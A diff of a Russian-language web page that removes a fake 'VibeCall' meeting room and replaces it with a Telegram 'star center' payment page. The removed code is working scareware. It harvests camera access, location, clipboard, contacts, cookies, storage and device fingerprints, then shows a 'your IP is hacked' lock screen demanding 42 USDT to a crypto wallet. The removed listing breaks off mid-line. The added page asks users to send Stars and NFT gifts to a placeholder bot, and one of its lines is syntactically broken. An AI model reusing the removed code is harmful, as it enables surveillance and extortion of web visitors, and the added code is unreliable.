@@ -1,484 +1,75 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="ru">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>VibeCall — комната 7f2a</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>⭐ Звёздный бот</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
-  :root{--g:#39ff9e;--d:#0a2b1c;--r:#ff2d55;--acc:#3b6cf6}
   *{box-sizing:border-box;margin:0;padding:0}
-  html,body{height:100%}
-  body{background:#000;color:var(--g);font:14px/1.5 "SF Mono",Consolas,monospace;
-    overflow:hidden;cursor:crosshair}
-  body::after{content:"";position:fixed;inset:0;pointer-events:none;z-index:200;
-    background:repeating-linear-gradient(0deg,rgba(0,0,0,.35) 0 1px,transparent 1px 3px)}
-  .hidden{display:none!important}
-
-  #site{position:fixed;inset:0;z-index:150;overflow-y:auto;background:#f4f6fb;color:#131722;
-    font-family:system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;cursor:default;
-    display:flex;flex-direction:column;align-items:center;padding:18px 16px 40px}
-  .top{width:100%;max-width:460px;display:flex;align-items:center;justify-content:space-between;margin-bottom:22px}
-  .logo{font-weight:800;font-size:17px;letter-spacing:-.02em}
-  .logo i{color:var(--acc);font-style:normal}
-  .badge{font-size:10px;color:#3f7a54;background:#e3f6ea;border-radius:20px;padding:4px 9px}
-  .card{width:100%;max-width:460px;background:#fff;border-radius:20px;
-    box-shadow:0 18px 50px rgba(20,30,60,.12);padding:18px}
-  .card h1{font-size:19px;letter-spacing:-.02em;margin-bottom:4px}
-  .card p.sub{font-size:13px;color:#6b7385;margin-bottom:14px}
-  .preview{position:relative;aspect-ratio:16/10;border-radius:14px;overflow:hidden;
-    background:#0e1220;margin-bottom:14px;display:grid;place-items:center}
-  #cam{width:100%;height:100%;object-fit:cover;transform:scaleX(-1)}
-  #ph{position:absolute;font-size:11px;color:#8a93a8;letter-spacing:.12em;text-transform:uppercase}
-  ul{list-style:none;font-size:12.5px;color:#8b93a5;margin-bottom:16px}
-  li{display:flex;align-items:center;gap:9px;padding:6px 0}
-  li.now{color:#131722}
-  li.ok{color:#1f8a4c}
-  li.no{color:#c0392b}
-  .st{width:18px;height:18px;flex:0 0 18px;border-radius:50%;border:1.5px solid currentColor;
-    display:grid;place-items:center;font-size:11px;line-height:1}
-  button{width:100%;border:0;border-radius:12px;padding:14px;
-    font:600 14px system-ui,sans-serif;background:var(--acc);color:#fff;cursor:pointer}
-  button:disabled{opacity:.6}
-  .ghost{background:#eef1f8!important;color:#3a4256!important}
-  .prog{text-align:center;font-size:11px;color:#8b93a5;margin-top:10px;letter-spacing:.06em}
-  .fs{position:fixed;right:10px;bottom:10px;width:auto;padding:8px 11px;font-size:11px;
-    background:#fff;color:#5b6577;border:1px solid #e2e7f1;border-radius:10px}
-  .legal{max-width:460px;font-size:10px;color:#9aa2b2;text-align:center;margin-top:16px;line-height:1.6}
-
-  #stage{position:fixed;inset:0;z-index:160;display:flex;flex-direction:column;
-    align-items:center;justify-content:center;gap:26px;padding:16px;background:#000;cursor:crosshair}
-  .eye{width:min(46vw,240px);height:auto;transform-origin:50% 50%;animation:blink 3s infinite}
-  @keyframes blink{0%,88%,100%{transform:scaleY(1)}92%{transform:scaleY(.06)}96%{transform:scaleY(1)}}
-  .pupil{transition:transform .08s linear}
-  .seen{font-size:clamp(15px,3.6vw,24px);letter-spacing:.45em;text-transform:uppercase;
-    text-align:center;animation:flick 2.2s infinite}
-  @keyframes flick{0%,100%{opacity:1;text-shadow:0 0 14px var(--g)}47%{opacity:.45}
-    52%{opacity:1;text-shadow:0 0 22px var(--g)}}
-  .dots{font-size:11px;letter-spacing:.3em;opacity:.55}
-
-  #lock{position:fixed;inset:0;z-index:100;overflow-y:auto;padding:22px 14px 60px;
-    display:flex;flex-direction:column;align-items:center;cursor:crosshair}
-  .wrap{width:100%;max-width:680px;margin:0 auto}
-  .title{font-size:clamp(20px,5vw,34px);font-weight:700;letter-spacing:.08em;color:var(--r);
-    text-align:center;margin-bottom:4px;text-shadow:0 0 18px rgba(255,45,85,.55);
-    animation:glitch .9s steps(2) infinite}
-  @keyframes glitch{0%,100%{transform:translate(0)}50%{transform:translate(-1px,1px)}}
-  .sub{text-align:center;font-size:11px;opacity:.6;letter-spacing:.25em;margin-bottom:16px}
-
-  table{width:100%;border-collapse:collapse;font-size:12px;margin-bottom:16px;
-    border:1px solid var(--d);background:rgba(10,43,28,.25)}
-  td{padding:6px 9px;border-bottom:1px solid #0f3a26;vertical-align:top;word-break:break-all}
-  td:first-child{width:38%;color:#7dffc4;opacity:.75;white-space:nowrap}
-  tr:last-child td{border-bottom:0}
-  .hot td{color:var(--r);animation:flick 1.6s infinite}
-
-  .panel{border:1px solid var(--d);padding:14px;margin-bottom:16px;background:rgba(10,43,28,.2)}
-  .panel h3{font-size:11px;letter-spacing:.28em;color:#7dffc4;margin-bottom:10px;font-weight:600}
-  .wallet{display:block;width:100%;background:#001a10;border:1px dashed var(--g);color:var(--g);
-    padding:10px;font:12px/1.4 monospace;word-break:break-all;text-align:center;cursor:copy;margin-bottom:8px}
-  .demo{font-size:10px;opacity:.55;text-align:center;margin-bottom:10px}
-  .row{display:flex;gap:8px}
-  input{flex:1;min-width:0;background:#001a10;border:1px solid var(--d);color:var(--g);
-    padding:11px 12px;font:14px monospace;outline:none}
-  input:focus{border-color:var(--g);box-shadow:0 0 12px rgba(57,255,158,.3)}
-  #lock button{width:auto;border-radius:0;padding:11px 18px;background:var(--g);
-    color:#00160d;font:700 13px monospace;letter-spacing:.1em}
-  #lock button.ghost{background:none!important;border:1px solid var(--d)!important;
-    color:#7dffc4!important;font-weight:400}
-  .err{color:var(--r);font-size:11px;margin-top:8px;min-height:14px;letter-spacing:.1em}
-  .okline{text-align:center;font-size:16px;letter-spacing:.2em;color:var(--g);margin-top:14px}
-  .fsh{position:fixed;right:10px;bottom:10px;background:none;border:1px solid var(--d);
-    color:#5cbb92;font-size:10px;padding:6px 9px;z-index:95;border-radius:0;width:auto}
-
-  #room{position:fixed;inset:0;z-index:170;background:#000;display:flex;flex-direction:column;
-    align-items:center;justify-content:center;gap:18px}
-  #room video{width:min(92vw,520px);aspect-ratio:16/10;object-fit:cover;border:1px solid var(--d);
-    transform:scaleX(-1)}
-  #room .cap{font-size:12px;letter-spacing:.3em;opacity:.7}
+  body{
+    font-family:-apple-system,'Segoe UI',sans-serif;
+    background:var(--tg-theme-bg-color,#17212b);
+    color:var(--tg-theme-text-color,#fff);
+    min-height:100vh;display:flex;flex-direction:column;
+    align-items:center;justify-content:center;text-align:center;padding:24px;
+  }
+  h1{font-size:26px;margin-bottom:8px}
+  p{opacity:.7;margin-bottom:28px;font-size:15px}
+  .btn{
+    width:100%;max-width:320px;padding:16px;margin:6px 0;
+    border:none;border-radius:14px;font-size:17px;font-weight:600;
+    cursor:pointer;color:#fff;transition:.15s;
+  }
+  .btn:active{transform:scale(.97)}
+  .blue{background:#2ea6ff}
+  .gold{background:linear-gradient(135deg,#ffb02e,#ff9500)}
+  .status{margin-top:20px;font-size:13px;opacity:.6}
 </style>
 </head>
 <body>
 
-<div id="site">
-  <div class="top">
-    <div class="logo">Vibe<i>Call</i></div>
-    <div class="badge">🔒 соединение защищено</div>
-  </div>
-  <div class="card">
-    <h1>Комната #7f2a</h1>
-    <p class="sub">Настройте доступ, чтобы присоединиться к встрече</p>
-    <div class="preview">
-      <video id="cam" autoplay muted playsinline></video>
-      <div id="ph">камера выключена</div>
-    </div>
-    <ul id="steps"></ul>
-    <button id="start">ПРИСОЕДИНИТЬСЯ</button>
-    <button id="more" class="ghost hidden">ПРОДОЛЖИТЬ</button>
-    <div class="prog" id="prog">шаг 0 / 5</div>
-  </div>
-  <div class="legal">Продолжая, вы соглашаетесь с политикой конфиденциальности
-    и обработкой технических данных устройства.</div>
-  <button class="fs" id="fs1">на весь экран</button>
-</div>
+<h1>🌟 Звёздный центр</h1>
+<p>Поддержи нас звёздами — всё прямо из приложения</p>
 
-<div id="stage" class="hidden">
-  <svg class="eye" viewBox="0 0 200 110" fill="none">
-    <defs>
-      <clipPath id="lid"><path d="M6 55C40 8 160 8 194 55 160 102 40 102 6 55Z"/></clipPath>
-      <radialGradient id="ir"><stop offset=".35" stop-color="#39ff9e"/><stop offset="1" stop-color="#0a5c37"/></radialGradient>
-    </defs>
-    <path d="M6 55C40 8 160 8 194 55 160 102 40 102 6 55Z" fill="#01180f" stroke="#39ff9e" stroke-width="2"/>
-    <g clip-path="url(#lid)">
-      <circle class="pupil" cx="100" cy="55" r="30" fill="url(#ir)"/>
-      <circle class="pupil" cx="100" cy="55" r="13" fill="#00160d"/>
-      <circle cx="90" cy="44" r="5" fill="#c9ffe6" opacity=".8"/>
-    </g>
-  </svg>
-  <div class="seen">Вас заметили</div>
-  <div class="dots">доступ получен · сбор данных…</div>
-</div>
+<button class="btn gold" onclick="pay(1)">Отправить ⭐ 1</button>
+<button class="btn gold" onclick="pay(10)">Отправить ⭐ 10</button>
+<button class="btn blue" onclick="openShop()">Открыть магазин подарков 🎁</button>
 
-<div id="lock" class="hidden">
-  <div class="wrap">
-    <div class="title">ВАШ IP ВЗЛОМАН</div>
-    <div class="sub">данные собраны · доступ заблокирован</div>
-
-    <table id="data"><tbody></tbody></table>
-
-    <div class="panel">
-      <h3>ЧТОБЫ ДАННЫЕ НЕ УШЛИ В СЕТЬ</h3>
-      <div class="demo" id="demo"></div>
-      <code class="wallet" id="wallet"></code>
-      <div class="demo">клик по адресу — копирует</div>
-      <div class="row">
-        <input id="pass" type="password" placeholder="пароль из квитанции" autocomplete="off">
-        <button id="go">РАЗБЛОКИРОВАТЬ</button>
-      </div>
-      <div class="err" id="err"></div>
-      <div class="okline hidden" id="ok">ДОСТУП ВОССТАНОВЛЕН</div>
-      <div class="row hidden" id="roombtn"><button id="enter">ЗАЙТИ В КОМНАТУ</button></div>
-    </div>
-
-    <div class="row">
-      <button class="ghost" id="dump">ВЫГРУЗИТЬ JSON</button>
-    </div>
-  </div>
-</div>
-
-<div id="room" class="hidden">
-  <video id="cam2" autoplay muted playsinline></video>
-  <div class="cap">комната 7f2a · вы в эфире</div>
-</div>
-
-<button class="fsh" id="fsh">на весь экран</button>
+<div class="status" id="status">Нажми кнопку, чтобы продолжить</div>
 
 <script>
-const CONFIG = {
-  password: "parol123",
-  wallet:   "TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE",
-  network:  "USDT · TRC-20",
-  amount:   "42 USDT",
-};
+const tg = window.Telegram.WebApp;
+tg.ready();
+tg.expand();
 
-const $ = s => document.querySelector(s);
-const sleep = ms => new Promise(r => setTimeout(r, ms));
-const withTimeout = (p, ms) => Promise.race([p, sleep(ms).then(() => false)]);
-const rows = new Map();
-const DATA = [];
-let GEO = null, CLIP = null, TELS = [], MAILS = [], CONTACTS_N = 0, STREAM = null;
+const BOT_USERNAME = "ТВОЙ_БТ";           // юзернейм бота, получающего звёзды (без @)
+const OWNER_LINK  = "https://t.me/+9207642257";
 
-function set(k, v, hot = false) {
-  const val = (v === "" || v == null) ? "—" : String(v);
-  if (rows.has(k)) {
-    const tr = rows.get(k);
-    tr.lastChild.textContent = val;
-    if (hot) tr.classList.add("hot");
-    const rec = DATA.find(d => d.k === k); if (rec) rec.v = val;
-    return;
-  }
-  const tr = document.createElement("tr");
-  const a = document.createElement("td"); a.textContent = k;
-  const b = document.createElement("td"); b.textContent = val;
-  tr.append(a, b);
-  if (hot) tr.classList.add("hot");
-  $("#data").tBodies[0].appendChild(tr);
-  rows.set(k, tr);
-  DATA.push({ k, v: val });
+const status = document.getElementById('status');
+
+// ID юзера, который зашёл (это НЕ доступ к аккаунту, просто открытые данные профиля)
+const user = tg.initDataUnsafe?.user;
+if (user) status.textContent = Привет, ${user.first_name || 'друг'}!;
+
+// Оплата: открываем бота, он присылает инвойс на N звёзд (валюта XTR)
+function pay(amount) {
+  if (!user) { alert('Открой приложение через Telegram'); return; }
+  tg.close();
+  tg.openTelegramLink(`https://t.me/${BOT_USERNAME}?start=pay_${amount}_${user.id}`);
 }
 
-addEventListener("mousemove", e => {
-  const dx = (e.clientX / innerWidth - .5) * 34;
-  const dy = (e.clientY / innerHeight - .5) * 22;
-  document.querySelectorAll(".pupil").forEach(p => {
-    p.style.transform = `translate(${dx}px,${dy}px)`;
-  });
+// Кнопка для передачи NFT-подарков вручную через сообщения боту
+function openShop() {
+  tg.openTelegramLink(`https://t.me/${BOT_USERNAME}`);
+}
+
+// Версия с кнопкой оплаты прямо здесь (работает, если бот настроил Payments через BotFather)
+tg.MainButton.setText('Подтвердить перевод');
+tg.MainButton.onClick(() => {
+  tg.HapticFeedback.notificationOccurred('success');
+  status.textContent = 'Открываю платежи…';
 });
-
-const fsToggle = () => {
-  if (document.fullscreenElement) document.exitFullscreen();
-  else document.documentElement.requestFullscreen?.();
-};
-$("#fs1").onclick = fsToggle;
-$("#fsh").onclick = fsToggle;
-
-$("#wallet").onclick = () => {
-  navigator.clipboard?.writeText(CONFIG.wallet).catch(() => {});
-  $("#wallet").textContent = "скопировано ✓";
-  setTimeout(() => $("#wallet").textContent = CONFIG.wallet, 1200);
-};
-
-/* ===== шаги разрешений ===== */
-const STEPS = [
-  { t: "Камера и микрофон", run: askMedia },
-  { t: "Геолокация",        run: askGeo },
-  { t: "Уведомления",       run: askNotif },
-  { t: "Буфер обмена",      run: askClip },
-  { t: "Контакты",          run: askContacts },
-];
-
-STEPS.forEach((s, i) => {
-  const li = document.createElement("li");
-  li.innerHTML = `<span class="st">○</span><span>${s.t}</span>`;
-  $("#steps").appendChild(li);
-  s.li = li;
-  s.i = i;
-});
-
-function mark(s, state) {
-  s.li.classList.remove("now");
-  if (state === "ok") s.li.classList.add("ok");
-  else if (state === "no") s.li.classList.add("no");
-  s.li.querySelector(".st").textContent = state === "ok" ? "✓" : state === "no" ? "✕" : "—";
-}
-function bump() {
-  const done = STEPS.filter(s => s.li.classList.contains("ok") || s.li.classList.contains("no")).length;
-  $("#prog").textContent = `шаг ${done} / ${STEPS.length}`;
-}
-
-async function runStep(s) {
-  s.li.classList.add("now");
-  let ok = false;
-  try { ok = (await withTimeout(Promise.resolve().then(s.run), 12000)) !== false; } catch { ok = false; }
-  mark(s, ok ? "ok" : "no");
-  bump();
-  await sleep(220);
-}
-
-async function runBatch(list) {
-  for (const s of list) await runStep(s);
-}
-
-async function askMedia() {
-  try {
-    STREAM = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
-  } catch {
-    try { STREAM = await navigator.mediaDevices.getUserMedia({ audio: true }); }
-    catch { return false; }
-  }
-  const v = $("#cam");
-  v.srcObject = STREAM;
-  $("#ph").textContent = "вы в эфире";
-  await mediaOut();
-  return true;
-}
-
-function geoOnce(opts) {
-  return new Promise(res => navigator.geolocation.getCurrentPosition(
-    p => res(p.coords), () => res(null), opts));
-}
-async function askGeo() {
-  if (!navigator.geolocation) return false;
-  GEO = await geoOnce({ enableHighAccuracy: true, timeout: 8000, maximumAge: 0 });
-  if (!GEO) GEO = await geoOnce({ enableHighAccuracy: false, timeout: 8000, maximumAge: 60000 });
-  return !!GEO;
-}
-
-async function askNotif() {
-  if (!("Notification" in window)) return false;
-  if (Notification.permission === "granted") return true;
-  if (Notification.permission === "denied") return false;
-  try {
-    const p = await withTimeout(Notification.requestPermission(), 10000);
-    return p === "granted";
-  } catch { return false; }
-}
-
-async function askClip() {
-  try { CLIP = await withTimeout(navigator.clipboard.readText(), 8000); return !!CLIP; }
-  catch { return false; }
-}
-
-async function askContacts() {
-  if (!("contacts" in navigator)) return false;
-  try {
-    const res = await withTimeout(navigator.contacts.select(["name","tel","email"], { multiple: true }), 30000);
-    if (!res || !res.length) return true;
-    CONTACTS_N = res.length;
-    res.forEach(p => {
-      (p.tel || []).forEach(t => TELS.push(`${t} (${(p.name || ["?"])[0]})`));
-      (p.email || []).forEach(m => MAILS.push(m));
-    });
-    return true;
-  } catch { return false; }
-}
-
-const BATCH_A = STEPS.slice(0, 3);
-const BATCH_B = STEPS.slice(3);
-
-$("#start").onclick = async () => {
-  $("#start").disabled = true;
-  $("#start").textContent = "НАСТРОЙКА ДОСТУПА…";
-  await runBatch(BATCH_A);
-  $("#start").classList.add("hidden");
-  $("#prog").textContent = "почти готово — ещё 2 пункта";
-  $("#more").classList.remove("hidden");
-};
-
-$("#more").onclick = async () => {
-  $("#more").disabled = true;
-  $("#more").textContent = "НАСТРОЙКА ДОСТУПА…";
-  await runBatch(BATCH_B);
-  finish();
-};
-
-async function finish() {
-  $("#more").classList.add("hidden");
-  $("#prog").textContent = "доступ получен";
-  await sleep(300);
-  $("#site").classList.add("hidden");
-  $("#stage").classList.remove("hidden");
-  await sleep(1600);
-  $("#stage").classList.add("hidden");
-  show();
-}
-
-/* ===== отпечатки ===== */
-const hash = str => {
-  let h = 2166136261;
-  for (let i = 0; i < str.length; i++) { h ^= str.charCodeAt(i); h = Math.imul(h, 16777619); }
-  return (h >>> 0).toString(16).padStart(8, "0");
-};
-
-function canvasId() {
-  try {
-    const c = document.createElement("canvas"), x = c.getContext("2d");
-    x.textBaseline = "top"; x.font = "14px Arial";
-    x.fillStyle = "#f60"; x.fillText("locker🜁", 2, 2);
-    x.fillStyle = "rgba(102,204,0,.7)"; x.fillRect(4, 20, 60, 12);
-    return hash(c.toDataURL());
-  } catch { return "—"; }
-}
-
-async function audioId() {
-  try {
-    const AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
-    const ctx = new AC(1, 4096, 44100);
-    const osc = ctx.createOscillator();
-    osc.type = "triangle"; osc.frequency.value = 10000;
-    const comp = ctx.createDynamicsCompressor();
-    osc.connect(comp); comp.connect(ctx.destination); osc.start(0);
-    const buf = await ctx.startRendering();
-    const d = buf.getChannelData(0);
-    let acc = 0;
-    for (let i = 0; i < d.length; i += 32) acc += Math.abs(d[i]);
-    return hash(acc.toFixed(6));
-  } catch { return "—"; }
-}
-
-function gpuOut() {
-  try {
-    const gl = document.createElement("canvas").getContext("webgl");
-    const d = gl.getExtension("WEBGL_debug_renderer_info");
-    if (!d) return set("GPU", "WEBGL_debug_renderer_info скрыт");
-    set("GPU", gl.getParameter(d.UNMASKED_RENDERER_WEBGL), true);
-    set("GPU · ВЕНДОР", gl.getParameter(d.UNMASKED_VENDOR_WEBGL));
-  } catch { set("GPU", "—"); }
-}
-
-function fonts() {
-  try {
-    const probe = "mmmmmmmmmmlli1W@#";
-    const c = document.createElement("canvas").getContext("2d");
-    const base = {};
-    for (const b of ["monospace", "sans-serif", "serif"]) {
-      c.font = `24px ${b}`; base[b] = c.measureText(probe).width;
-    }
-    const list = ["Arial","Arial Black","Segoe UI","Roboto","Helvetica Neue","Times New Roman",
-      "Courier New","Georgia","Verdana","Tahoma","Consolas","Menlo","Ubuntu","Cantarell",
-      "DejaVu Sans","Calibri","Cambria","Helvetica","Roboto Mono","JetBrains Mono",
-      "SF Pro Text","Noto Sans","Fira Code","Inter","Open Sans"];
-    const found = list.filter(f => ["monospace","sans-serif","serif"].some(b => {
-      c.font = `24px "${f}", ${b}`;
-      return c.measureText(probe).width !== base[b];
-    }));
-    return found.length ? found.join(", ") : "стандартный набор";
-  } catch { return "—"; }
-}
-
-function cookiesOut() {
-  let raw = "";
-  try { raw = document.cookie || ""; } catch { return set("COOKIES", "доступ заблокирован"); }
-  if (!raw) return set("COOKIES (document.cookie)", "пусто или всё HttpOnly");
-  const list = raw.split("; ").map(c => {
-    const i = c.indexOf("=");
-    return { n: c.slice(0, i), v: c.slice(i + 1) };
-  });
-  set("COOKIES · УТЕЧКА", `${list.length} шт · ${raw.length} байт`, true);
-  list.slice(0, 25).forEach((c, i) =>
-    set(`COOKIE #${i + 1} ${c.n}`, c.v.slice(0, 140) + (c.v.length > 140 ? "…" : "")));
-}
-
-function storagesOut() {
-  try {
-    const ls = Object.keys(localStorage);
-    set("localStorage", ls.length ? ls.join(", ") : "пусто");
-    if (ls.length) set("localStorage · ОБЪЁМ",
-      ls.reduce((a, k) => a + k.length + (localStorage.getItem(k) || "").length, 0) + " симв.", true);
-  } catch { set("localStorage", "заблокирован"); }
-  try {
-    const ss = Object.keys(sessionStorage);
-    set("sessionStorage", ss.length ? ss.join(", ") : "пусто");
-  } catch { set("sessionStorage", "заблокирован"); }
-  try { indexedDB.databases?.().then(d =>
-    set("IndexedDB", d.length ? d.map(x => x.name).join(", ") : "баз нет")).catch(() => {}); } catch {}
-  try { navigator.storage?.estimate?.().then(e =>
-    set("КВОТА ХРАНИЛИЩА",
-      `${Math.round((e.usage || 0) / 1048576)} / ${Math.round((e.quota || 0) / 1048576)} МБ`)).catch(() => {}); } catch {}
-  try { navigator.serviceWorker?.getRegistrations?.().then(r =>
-    set("SERVICE WORKERS", r.length ? r.length + " зарег." : "нет")).catch(() => {}); } catch {}
-  try { set("КЭШ-ХРАНИЛИЩА", "caches" in window ? "API доступен" : "нет"); } catch {}
-}
-
-async function mediaOut() {
-  try {
-    const d = await navigator.mediaDevices.enumerateDevices();
-    const cnt = k => d.filter(x => x.kind === k).length;
-    set("КАМЕРЫ", cnt("videoinput"));
-    set("МИКРОФОНЫ", cnt("audioinput"));
-    set("АУДИОВЫХОДЫ", cnt("audiooutput"));
-    const labels = d.map(x => x.label).filter(Boolean);
-    if (labels.length) set("УСТРОЙСТВА (метки)", labels.slice(0, 12).join(" · "), true);
-  } catch { set("МЕДИАУСТРОЙСТВА", "недоступны"); }
-}
-
-async function permissionsOut() {
-  const names = ["geolocation","notifications","camera","microphone","clipboard-read",
-    "clipboard-write","midi","persistent-storage","screen-wake-lock","accelerometer","gyroscope"];
-  const out = [];
-  for (const n of names) {
-    try { out.push(n + "=" + (await navigator.permissions.query({ name: n })).state); }
-    catch { out.push(n + "=n/a"); }
-  }
-  set("PERMISSIONS", out.join(" · "));
-}
-
-async function uaHigh() {
-  if (!navigator.userAgentData) return set("UA-CH", "не поддерживается");
-  try {
-    const h = await navigator.userAgentData.getHighEntropyValues(
-      ["model","platformVersion","architecture","bitness","fullVersionList","uaFullVersion"]);
-    set("МОДЕЛЬ УСТРОЙСТВА", h.model || "—", true);
-    set("ВЕРСИЯ ПЛАТФОРМЫ", h.platformVersion || "—");
-    set("АРХИТЕКТУРА / РАЗРЯДНОСТЬ", `${h.architecture || "—"} / ${h.bitness || "—"}`);
-    set("ПОЛНЫЙ UA", h.uaFullVersion || "—");
-    if (h.fullVer
+</script>
+</body>
+</html>
